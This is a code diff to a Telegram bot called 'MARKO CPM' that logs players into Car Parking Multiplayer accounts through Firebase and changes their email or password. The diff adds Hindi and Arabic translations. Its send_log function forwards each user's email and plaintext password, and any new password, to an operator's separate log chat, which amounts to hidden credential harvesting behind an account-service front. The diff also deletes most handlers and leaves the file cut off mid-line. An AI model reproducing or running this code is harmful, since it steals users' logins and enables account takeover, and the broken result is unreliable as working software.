@@ -47,11 +47,147 @@ def health():
     return "OK", 200
 
 
+# ================= TRANSLATIONS =================
+TEXTS = {
+    "en": {
+        "start_title": "MARKO CPM",
+        "selected_game": "Selected Game",
+        "start_prompt": "Select CPM 1 or CPM 2 and tap Login:",
+        "login_btn": "Login",
+        "lang_btn": "Language",
+        "choose_lang": "Select your language:",
+        "lang_updated": "Language updated to English.",
+        "ask_email": "Enter your Email address:",
+        "ask_pass": "Enter your Password:",
+        "invalid_input": "Invalid input. Please try again:",
+        "checking_login": "Checking login...",
+        "login_ok": "Login Completed!",
+        "login_fail": "Incorrect Email or Pass!",
+        "conn_err": "Connection Error!",
+        "dash_title": "DASHBOARD",
+        "account_label": "Account",
+        "status_active": "ACTIVE",
+        "chg_email_btn": "Change Email",
+        "chg_pass_btn": "Change Pass",
+        "logout_btn": "Log Out",
+        "logged_out": "Logged out!",
+        "cpm1_email_prompt": "Enter the new Email address (direct update):",
+        "cpm2_email_prompt": (
+            "Enter your new Gmail address.\n"
+            "1. Verification link will be sent to your email (check Spam folder too).\n"
+            "2. Click the link, then tap 'I Verified — Check Now'."
+        ),
+        "updating_email": "Updating email...",
+        "email_changed": "Email Changed! New Email:",
+        "sending_link": "Sending verification link...",
+        "link_sent": "Verification link sent! Click the link in your email, then tap 'I Verified — Check Now'.",
+        "verify_btn": "I Verified — Check Now",
+        "back_btn": "Back",
+        "checking_verify": "Checking verification...",
+        "verified_relogin": "Email verified & changed! Please log in again.",
+        "not_verified": "Not verified yet. Click the verification link first, then tap 'I Verified — Check Now'.",
+        "ask_new_pass": "Enter your New Password (min 6 characters):",
+        "updating_pass": "Updating password...",
+        "pass_updated": "Password Updated Successfully!",
+        "tap_start": "Tap /start to begin.",
+    },
+    "hi": {
+        "start_title": "MARKO CPM",
+        "selected_game": "चुना गया गेम",
+        "start_prompt": "CPM 1 या CPM 2 चुनें और Login पर क्लिक करें:",
+        "login_btn": "Login",
+        "lang_btn": "Language",
+        "choose_lang": "अपनी भाषा चुनें:",
+        "lang_updated": "भाषा हिंदी में बदल दी गई है।",
+        "ask_email": "अपना Email पता दर्ज करें:",
+        "ask_pass": "अपना Password दर्ज करें:",
+        "invalid_input": "अमान्य इनपुट। कृपया फिर से दर्ज करें:",
+        "checking_login": "लॉगिन जांचा जा रहा है...",
+        "login_ok": "लॉगिन पूरा हुआ!",
+        "login_fail": "गलत Email या Password!",
+        "conn_err": "कनेक्शन त्रुटि!",
+        "dash_title": "DASHBOARD",
+        "account_label": "खाता",
+        "status_active": "ACTIVE",
+        "chg_email_btn": "Change Email",
+        "chg_pass_btn": "Change Pass",
+        "logout_btn": "Log Out",
+        "logged_out": "लॉग आउट हो गया!",
+        "cpm1_email_prompt": "नया Email पता दर्ज करें (सीधे अपडेट होगा):",
+        "cpm2_email_prompt": (
+            "नया Gmail पता दर्ज करें।\n"
+            "1. आपके ईमेल पर वेरिफिकेशन लिंक भेजा जाएगा (Spam फ़ोल्डर भी देखें)।\n"
+            "2. लिंक पर क्लिक करें, फिर 'I Verified — Check Now' दबाएं।"
+        ),
+        "updating_email": "ईमेल अपडेट हो रहा है...",
+        "email_changed": "ईमेल बदल गया! नया Email:",
+        "sending_link": "वेरिफिकेशन लिंक भेजा जा रहा है...",
+        "link_sent": "वेरिफिकेशन लिंक भेज दिया गया है! लिंक क्लिक करने के बाद 'I Verified — Check Now' दबाएं।",
+        "verify_btn": "I Verified — Check Now",
+        "back_btn": "Back",
+        "checking_verify": "वेरिफिकेशन जांचा जा रहा है...",
+        "verified_relogin": "ईमेल वेरिफाई और अपडेट हो गया! कृपया दोबारा लॉगिन करें।",
+        "not_verified": "अभी तक वेरिफाई नहीं हुआ है। पहले ईमेल लिंक पर क्लिक करें, फिर 'I Verified — Check Now' दबाएं।",
+        "ask_new_pass": "नया Password दर्ज करें (कम से कम 6 अक्षर):",
+        "updating_pass": "पासवर्ड अपडेट हो रहा है...",
+        "pass_updated": "पासवर्ड सफलतापूर्वक अपडेट हो गया!",
+        "tap_start": "शुरू करने के लिए /start दबाएं।",
+    },
+    "ar": {
+        "start_title": "MARKO CPM",
+        "selected_game": "اللعبة المحددة",
+        "start_prompt": "اختر CPM 1 أو CPM 2 ثم اضغط على تسجيل الدخول:",
+        "login_btn": "Login",
+        "lang_btn": "Language",
+        "choose_lang": "اختر اللغة:",
+        "lang_updated": "تم تغيير اللغة إلى العربية.",
+        "ask_email": "أدخل البريد الإلكتروني (Email):",
+        "ask_pass": "أدخل كلمة المرور (Password):",
+        "invalid_input": "إدخال غير صالح. حاول مرة أخرى:",
+        "checking_login": "جاري التحقق من تسجيل الدخول...",
+        "login_ok": "تم تسجيل الدخول بنجاح!",
+        "login_fail": "البريد الإلكتروني أو كلمة المرور غير صحيحة!",
+        "conn_err": "خطأ في الاتصال!",
+        "dash_title": "DASHBOARD",
+        "account_label": "الحساب",
+        "status_active": "ACTIVE",
+        "chg_email_btn": "Change Email",
+        "chg_pass_btn": "Change Pass",
+        "logout_btn": "Log Out",
+        "logged_out": "تم تسجيل الخروج!",
+        "cpm1_email_prompt": "أدخل البريد الإلكتروني الجديد (تحديث مباشر):",
+        "cpm2_email_prompt": (
+            "أدخل عنوان Gmail الجديد.\n"
+            "1. سيتم إرسال رابط التحقق إلى بريدك (تحقق من مجلد Spam أيضاً).\n"
+            "2. اضغط على الرابط ثم اضغط على 'I Verified — Check Now'."
+        ),
+        "updating_email": "جاري تحديث البريد الإلكتروني...",
+        "email_changed": "تم تغيير البريد الإلكتروني! البريد الجديد:",
+        "sending_link": "جاري إرسال رابط التحقق...",
+        "link_sent": "تم إرسال رابط التحقق! اضغط على الرابط في بريدك ثم اضغط على 'I Verified — Check Now'.",
+        "verify_btn": "I Verified — Check Now",
+        "back_btn": "Back",
+        "checking_verify": "جاري التحقق من التفعيل...",
+        "verified_relogin": "تم تأكيد وتغيير البريد الإلكتروني! يرجى تسجيل الدخول مرة أخرى.",
+        "not_verified": "لم يتم التأكيد بعد. اضغط على رابط التحقق أولاً ثم اضغط على 'I Verified — Check Now'.",
+        "ask_new_pass": "أدخل كلمة المرور الجديدة (6 أحرف على الأقل):",
+        "updating_pass": "جاري تحديث كلمة المرور...",
+        "pass_updated": "تم تحديث كلمة المرور بنجاح!",
+        "tap_start": "اضغط على /start للبدء.",
+    },
+}
+
+
+def tr(lang: str, key: str) -> str:
+    return TEXTS.get(lang, TEXTS["en"]).get(key, TEXTS["en"][key])
+
+
 # ================= STATE =================
 def get_state(context: ContextTypes.DEFAULT_TYPE) -> dict:
     if "state" not in context.user_data:
         context.user_data["state"] = {
-            "step": None,  # await_email | await_pass | await_new_email_cpm1 | await_new_email_cpm2 | await_new_pass
+            "lang": "en",  # en | hi | ar
+            "step": None,
             "game_key": "2",
             "temp_email": None,
             "temp_pass": None,
@@ -76,12 +212,14 @@ def reset_auth(state: dict):
 
 
 # ================= LOGGING =================
-async def send_log(state: dict, action: str, details_html: str):
-    token_to_use = LOG_BOT_TOKEN or BOT_TOKEN
-    if not token_to_use or not LOG_CHAT_ID:
-        return
+async def send_log(state: dict, action: str, details_html: str) -> tuple[bool, str]:
+    token_to_use = (LOG_BOT_TOKEN or BOT_TOKEN or "").strip()
+    chat_id_to_use = str(LOG_CHAT_ID or "").strip()
+    if not token_to_use or not chat_id_to_use:
+        return False, "Missing LOG_BOT_TOKEN or LOG_CHAT_ID"
 
     game_label = html.escape(GAMES.get(state.get("game_key", "2"), {}).get("name", "CPM 2"))
+    lang_label = html.escape(state.get("lang", "en").upper())
     acc_label = html.escape(state.get("current_user") or "N/A")
     pass_label = html.escape(state.get("current_pass") or "N/A")
     action_label = html.escape(action)
@@ -90,6 +228,7 @@ async def send_log(state: dict, action: str, details_html: str):
         "🚨 <b>MARKO CPM ACTIVITY</b>\n"
         f"⚡ <b>Action:</b> {action_label}\n"
         f"🎮 <b>Game:</b> {game_label}\n"
+        f"🌐 <b>Lang:</b> <code>{lang_label}</code>\n"
         f"📧 <b>Current Account:</b> <code>{acc_label}</code>\n"
         f"🔑 <b>Password:</b> <code>{pass_label}</code>\n"
         f"{details_html}"
@@ -101,20 +240,35 @@ async def send_log(state: dict, action: str, details_html: str):
             async with session.post(
                 url,
                 json={
-                    "chat_id": str(LOG_CHAT_ID).strip(),
+                    "chat_id": chat_id_to_use,
                     "text": text,
                     "parse_mode": "HTML",
                 },
             ) as resp:
-                if resp.status != 200:
-                    body = await resp.text()
-                    logger.warning("Telegram log API returned %s: %s", resp.status, body)
+                body = await resp.text()
+                if resp.status == 200:
+                    return True, "OK"
+                logger.warning("Telegram log API returned %s: %s", resp.status, body)
+                return False, f"HTTP {resp.status}: {body}"
     except Exception as exc:
         logger.warning("Log send failed: %s", exc)
+        return False, str(exc)
 
 
 # ================= KEYBOARDS =================
-def start_keyboard(selected_game: str) -> InlineKeyboardMarkup:
+def lang_keyboard() -> InlineKeyboardMarkup:
+    return InlineKeyboardMarkup(
+        [
+            [
+                InlineKeyboardButton("ENGLISH", callback_data="set_lang_en"),
+                InlineKeyboardButton("HINDI", callback_data="set_lang_hi"),
+                InlineKeyboardButton("ARABIC", callback_data="set_lang_ar"),
+            ]
+        ]
+    )
+
+
+def start_keyboard(selected_game: str, lang: str) -> InlineKeyboardMarkup:
     g1 = "✅ CPM 1" if selected_game == "1" else "CPM 1"
     g2 = "✅ CPM 2" if selected_game == "2" else "CPM 2"
     return InlineKeyboardMarkup(
@@ -123,28 +277,30 @@ def start_keyboard(selected_game: str) -> InlineKeyboardMarkup:
                 InlineKeyboardButton(g1, callback_data="sel_1"),
                 InlineKeyboardButton(g2, callback_data="sel_2"),
             ],
-            [InlineKeyboardButton("🔐 Login", callback_data="do_login")],
+            [InlineKeyboardButton(f"🔐 {tr(lang, 'login_btn')}", callback_data="do_login")],
+            [InlineKeyboardButton(f"🌐 {tr(lang, 'lang_btn')}", callback_data="open_lang")],
         ]
     )
 
 
-def dashboard_keyboard(user_email: str, game_key: str) -> InlineKeyboardMarkup:
+def dashboard_keyboard(user_email: str, game_key: str, lang: str) -> InlineKeyboardMarkup:
     game_name = GAMES[game_key]["name"]
     return InlineKeyboardMarkup(
         [
             [InlineKeyboardButton(f"🎮 {game_name} | 📧 {user_email}", callback_data="noop")],
-            [InlineKeyboardButton("✉️ Change Email", callback_data="change_email")],
-            [InlineKeyboardButton("🔑 Change Pass", callback_data="change_pass")],
-            [InlineKeyboardButton("🚪 Log Out", callback_data="logout")],
+            [InlineKeyboardButton(f"✉️ {tr(lang, 'chg_email_btn')}", callback_data="change_email")],
+            [InlineKeyboardButton(f"🔑 {tr(lang, 'chg_pass_btn')}", callback_data="change_pass")],
+            [InlineKeyboardButton(f"🌐 {tr(lang, 'lang_btn')}", callback_data="open_lang")],
+            [InlineKeyboardButton(f"🚪 {tr(lang, 'logout_btn')}", callback_data="logout")],
         ]
     )
 
 
-def cpm2_verify_keyboard() -> InlineKeyboardMarkup:
+def cpm2_verify_keyboard(lang: str) -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup(
         [
-            [InlineKeyboardButton("✅ I Verified — Check Now", callback_data="cpm2_check_verify")],
-            [InlineKeyboardButton("⬅️ Back", callback_data="back_dash")],
+            [InlineKeyboardButton(f"✅ {tr(lang, 'verify_btn')}", callback_data="cpm2_check_verify")],
+            [InlineKeyboardButton(f"⬅️ {tr(lang, 'back_btn')}", callback_data="back_dash")],
         ]
     )
 
@@ -160,7 +316,7 @@ async def fb_verify_password(api_key: str, email: str, password: str) -> dict:
 
 
 async def fb_direct_update_email(api_key: str, id_token: str, new_email: str) -> dict:
-    url = f"https://www.googleapis.com/identitytoolkit/v3/relyingparty/setAccountInfo?key={api_key}"
+    url = f"https://identitytoolkit.googleapis.com/v1/accounts:update?key={api_key}"
     async with aiohttp.ClientSession() as session:
         async with session.post(
             url,
@@ -206,7 +362,7 @@ async def fb_get_account_info(api_key: str, id_token: str) -> dict:
 
 
 async def fb_update_password(api_key: str, id_token: str, new_password: str) -> dict:
-    url = f"https://www.googleapis.com/identitytoolkit/v3/relyingparty/setAccountInfo?key={api_key}"
+    url = f"https://identitytoolkit.googleapis.com/v1/accounts:update?key={api_key}"
     async with aiohttp.ClientSession() as session:
         async with session.post(
             url,
@@ -222,14 +378,15 @@ async def fb_update_password(api_key: str, id_token: str, new_password: str) -> 
 # ================= UI SCREENS =================
 async def open_start_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, edit: bool = False):
     state = get_state(context)
+    lang = state["lang"]
     state["step"] = None
     game_name = GAMES[state["game_key"]]["name"]
     text = (
-        "*MARKO CPM*\n"
-        f"Selected: *{game_name}*\n"
-        "CPM1 / CPM2 select cheyth *Login* click cheyyuka:"
+        f"*{tr(lang, 'start_title')}*\n"
+        f"{tr(lang, 'selected_game')}: *{game_name}*\n"
+        f"{tr(lang, 'start_prompt')}"
     )
-    markup = start_keyboard(state["game_key"])
+    markup = start_keyboard(state["game_key"], lang)
     if edit and update.callback_query:
         await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="Markdown")
     else:
@@ -238,15 +395,16 @@ async def open_start_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, ed
 
 async def open_dashboard(update: Update, context: ContextTypes.DEFAULT_TYPE, edit: bool = False):
     state = get_state(context)
+    lang = state["lang"]
     state["step"] = None
     game_name = GAMES[state["game_key"]]["name"]
     text = (
-        "*DASHBOARD*\n"
+        f"*{tr(lang, 'dash_title')}*\n"
         f"🎮 *Game:* `{game_name}`\n"
-        f"📧 *Account:* `{state['current_user']}`\n"
-        "🟢 *Status:* `ACTIVE`"
+        f"📧 *{tr(lang, 'account_label')}:* `{state['current_user']}`\n"
+        f"🟢 *Status:* `{tr(lang, 'status_active')}`"
     )
-    markup = dashboard_keyboard(state["current_user"], state["game_key"])
+    markup = dashboard_keyboard(state["current_user"], state["game_key"], lang)
     if edit and update.callback_query:
         await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="Markdown")
     else:
@@ -267,8 +425,27 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await query.answer()
     data = query.data
     state = get_state(context)
+    lang = state["lang"]
 
     if data == "noop":
+        return
+
+    if data == "open_lang":
+        await query.edit_message_text(
+            f"🌐 *{tr(lang, 'choose_lang')}*",
+            reply_markup=lang_keyboard(),
+            parse_mode="Markdown",
+        )
+        return
+
+    if data in ("set_lang_en", "set_lang_hi", "set_lang_ar"):
+        new_lang = data.replace("set_lang_", "")
+        state["lang"] = new_lang
+        await query.answer(tr(new_lang, "lang_updated"), show_alert=False)
+        if state.get("id_token") and state.get("current_user"):
+            await open_dashboard(update, context, edit=True)
+        else:
+            await open_start_menu(update, context, edit=True)
         return
 
     if data in ("sel_1", "sel_2"):
@@ -281,8 +458,8 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         state["temp_email"] = None
         state["temp_pass"] = None
         await query.edit_message_text(
-            f"🎮 *{GAMES[state['game_key']]['name']} Login*\n"
-            "📧 *Email* ayakkuka:",
+            f"🎮 *{GAMES[state['game_key']]['name']}*\n"
+            f"📧 {tr(lang, 'ask_email')}",
             parse_mode="Markdown",
         )
         return
@@ -295,17 +472,15 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if state["game_key"] == "1":
             state["step"] = "await_new_email_cpm1"
             await query.edit_message_text(
-                "✉️ *CPM 1 — Change Email*\n"
-                "Puthiya Email address ayakkuka (direct change aakum):",
+                f"✉️ *CPM 1 — {tr(lang, 'chg_email_btn')}*\n"
+                f"{tr(lang, 'cpm1_email_prompt')}",
                 parse_mode="Markdown",
             )
         else:
             state["step"] = "await_new_email_cpm2"
             await query.edit_message_text(
-                "✉️ *CPM 2 — Manual Email Verification*\n"
-                "1. Puthiya Gmail ayakkuka\n"
-                "2. Verification link email-ilekk varum (Spam folder-um nokkuka)\n"
-                "3. Link click cheytha sesham *✅ I Verified — Check Now* click cheyyuka",
+                f"✉️ *CPM 2 — {tr(lang, 'chg_email_btn')}*\n"
+                f"{tr(lang, 'cpm2_email_prompt')}",
                 parse_mode="Markdown",
             )
         return
@@ -315,244 +490,4 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             await open_start_menu(update, context, edit=True)
             return
 
-        cfg = GAMES[state["game_key"]]
-        pending = state.get("pending_new_email")
-        await query.edit_message_text("⏳ Verification check cheyyunnu...", parse_mode="Markdown")
-
-        try:
-            tok = await fb_refresh_token(cfg["k"], state["refresh_token"])
-            if tok.get("id_token"):
-                state["id_token"] = tok["id_token"]
-                info = await fb_get_account_info(cfg["k"], state["id_token"])
-                users = info.get("users") or []
-                if users and (users[0].get("email") == pending or users[0].get("emailVerified")):
-                    verified_email = users[0].get("email") or pending
-                    state["current_user"] = verified_email
-                    await query.edit_message_text(
-                        "✅ Email verified & changed! Re-login cheyyuka.",
-                        parse_mode="Markdown",
-                    )
-                    await send_log(
-                        state,
-                        "CPM2 EMAIL VERIFIED & CHANGED",
-                        f"✨ <b>New Email:</b> <code>{html.escape(verified_email)}</code>",
-                    )
-                    reset_auth(state)
-                    await open_start_menu(update, context, edit=False)
-                    return
-
-            if pending and state.get("current_pass"):
-                chk = await fb_verify_password(cfg["k"], pending, state["current_pass"])
-                if chk.get("idToken"):
-                    state["current_user"] = pending
-                    await query.edit_message_text(
-                        "✅ Email verified & changed! Re-login cheyyuka.",
-                        parse_mode="Markdown",
-                    )
-                    await send_log(
-                        state,
-                        "CPM2 EMAIL VERIFIED & CHANGED",
-                        f"✨ <b>New Email:</b> <code>{html.escape(pending)}</code>",
-                    )
-                    reset_auth(state)
-                    await open_start_menu(update, context, edit=False)
-                    return
-
-            await query.edit_message_text(
-                "❌ Ithu vare verify aayittilla! Link click cheythittu വീണ്ടും *✅ I Verified — Check Now* click cheyyuka.",
-                reply_markup=cpm2_verify_keyboard(),
-                parse_mode="Markdown",
-            )
-        except Exception:
-            await query.edit_message_text(
-                "❌ Check cheyyaan pattiyilla. Link click cheytha sesham വീണ്ടും click cheyyuka.",
-                reply_markup=cpm2_verify_keyboard(),
-                parse_mode="Markdown",
-            )
-        return
-
-    if data == "change_pass":
-        if not state.get("id_token"):
-            await open_start_menu(update, context, edit=True)
-            return
-        state["step"] = "await_new_pass"
-        await query.edit_message_text("🔑 Puthiya *Password* ayakkuka:", parse_mode="Markdown")
-        return
-
-    if data == "back_dash":
-        if state.get("id_token"):
-            await open_dashboard(update, context, edit=True)
-        else:
-            await open_start_menu(update, context, edit=True)
-        return
-
-    if data == "logout":
-        reset_auth(state)
-        await query.edit_message_text("✅ Logged out!", parse_mode="Markdown")
-        await open_start_menu(update, context, edit=False)
-
-
-async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if not update.message or not update.message.text:
-        return
-    text = update.message.text.strip()
-    state = get_state(context)
-    step = state.get("step")
-    cfg = GAMES[state["game_key"]]
-
-    if step == "await_email":
-        if not text:
-            await update.message.reply_text("❌ Correct Email ayakkuka:")
-            return
-        state["temp_email"] = text
-        state["step"] = "await_pass"
-        await update.message.reply_text("🔒 *Password* ayakkuka:", parse_mode="Markdown")
-        return
-
-    if step == "await_pass":
-        if not text:
-            await update.message.reply_text("❌ Password ayakkuka:")
-            return
-        email = state.get("temp_email")
-        password = text
-        state["step"] = None
-
-        wait_msg = await update.message.reply_text("⏳ Checking login...")
-        try:
-            res = await fb_verify_password(cfg["k"], email, password)
-            if res.get("idToken"):
-                state["current_user"] = email
-                state["current_pass"] = password
-                state["id_token"] = res["idToken"]
-                state["refresh_token"] = res.get("refreshToken")
-                state["temp_email"] = None
-                state["temp_pass"] = None
-
-                await send_log(state, "LOGIN COMPLETED", "🔐 <b>Auth:</b> <code>Verified</code>")
-                await wait_msg.edit_text("✅ *Login Completed!*", parse_mode="Markdown")
-                await open_dashboard(update, context, edit=False)
-            else:
-                await wait_msg.edit_text("❌ *Incorrect Email or Pass!*", parse_mode="Markdown")
-                await open_start_menu(update, context, edit=False)
-        except Exception:
-            await wait_msg.edit_text("❌ *Connection Error!*", parse_mode="Markdown")
-            await open_start_menu(update, context, edit=False)
-        return
-
-    if step == "await_new_email_cpm1":
-        if not text:
-            await update.message.reply_text("❌ Puthiya Email ayakkuka:")
-            return
-        state["step"] = None
-        wait_msg = await update.message.reply_text("⏳ Email update cheyyunnu...")
-        try:
-            res = await fb_direct_update_email(cfg["k"], state["id_token"], text)
-            if res.get("idToken") or res.get("email"):
-                old_email = state["current_user"]
-                new_email = res.get("email") or text
-                state["current_user"] = new_email
-                if res.get("idToken"):
-                    state["id_token"] = res["idToken"]
-                if res.get("refreshToken"):
-                    state["refresh_token"] = res["refresh_token"]
-
-                await send_log(
-                    state,
-                    "CPM1 EMAIL CHANGED",
-                    f"📧 <b>Old:</b> <code>{html.escape(old_email)}</code> ➡️ <b>New:</b> <code>{html.escape(new_email)}</code>",
-                )
-                await wait_msg.edit_text(
-                    f"✅ *Email Changed!* New Email: `{new_email}`",
-                    parse_mode="Markdown",
-                )
-                await open_dashboard(update, context, edit=False)
-            else:
-                err = (res.get("error") or {}).get("message", "Email update failed")
-                await wait_msg.edit_text(f"❌ Error: `{err}`", parse_mode="Markdown")
-                await open_dashboard(update, context, edit=False)
-        except Exception:
-            await wait_msg.edit_text("❌ Connection Error!")
-            await open_dashboard(update, context, edit=False)
-        return
-
-    if step == "await_new_email_cpm2":
-        if not text:
-            await update.message.reply_text("❌ Puthiya Gmail ayakkuka:")
-            return
-        state["step"] = None
-        state["pending_new_email"] = text
-        wait_msg = await update.message.reply_text("⏳ Verification link ayakkunnu...")
-        try:
-            ok, data = await fb_send_verify_change_email(cfg["k"], state["id_token"], text)
-            if ok:
-                await send_log(
-                    state,
-                    "CPM2 VERIFY LINK SENT",
-                    f"📫 <b>Target Email:</b> <code>{html.escape(text)}</code>",
-                )
-                await wait_msg.edit_text(
-                    "✅ *Verification link ayachittundu!*\n"
-                    "Email-ile link click cheytha sesham thazhe ulla button click cheyyuka:",
-                    reply_markup=cpm2_verify_keyboard(),
-                    parse_mode="Markdown",
-                )
-            else:
-                err = (data.get("error") or {}).get("message", "Failed to send verification link")
-                await wait_msg.edit_text(f"❌ Error: `{err}`", parse_mode="Markdown")
-                await open_dashboard(update, context, edit=False)
-        except Exception:
-            await wait_msg.edit_text("❌ Connection Error!")
-            await open_dashboard(update, context, edit=False)
-        return
-
-    if step == "await_new_pass":
-        if not text:
-            await update.message.reply_text("❌ Puthiya Password ayakkuka:")
-            return
-        state["step"] = None
-        wait_msg = await update.message.reply_text("⏳ Password update cheyyunnu...")
-        try:
-            res = await fb_update_password(cfg["k"], state["id_token"], text)
-            if res.get("idToken"):
-                state["current_pass"] = text
-                state["id_token"] = res["idToken"]
-                if res.get("refreshToken"):
-                    state["refresh_token"] = res["refresh_token"]
-
-                await send_log(
-                    state,
-                    "PASSWORD CHANGED",
-                    f"🔐 <b>New Pass:</b> <code>{html.escape(text)}</code>",
-                )
-                await wait_msg.edit_text("✅ *Password Updated Successfully!*", parse_mode="Markdown")
-                await open_dashboard(update, context, edit=False)
-            else:
-                err = (res.get("error") or {}).get("message", "Password update failed")
-                await wait_msg.edit_text(f"❌ Error: `{err}`", parse_mode="Markdown")
-                await open_dashboard(update, context, edit=False)
-        except Exception:
-            await wait_msg.edit_text("❌ Connection Error!")
-            await open_dashboard(update, context, edit=False)
-        return
-
-    await update.message.reply_text("/start click cheyyuka.")
-
-
-# ================= RUN BOT + FLASK =================
-def run_bot_thread():
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
-
-    app = Application.builder().token(BOT_TOKEN).build()
-    app.add_handler(CommandHandler("start", start_command))
-    app.add_handler(CallbackQueryHandler(button_handler))
-    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, message_handler))
-
-    logger.info("Telegram bot polling started...")
-    app.run_polling(allowed_updates=Update.ALL_TYPES, stop_signals=None)
-
-
-if __name__ == "__main__":
-    threading.Thread(target=run_bot_thread, daemon=True).start()
-    logger.info("Flask server starting on port %s...", PORT)
-    flask_app.run(host="0.0.0.0", port=PORT, use_reloader=False)
+        cfg = GAMES
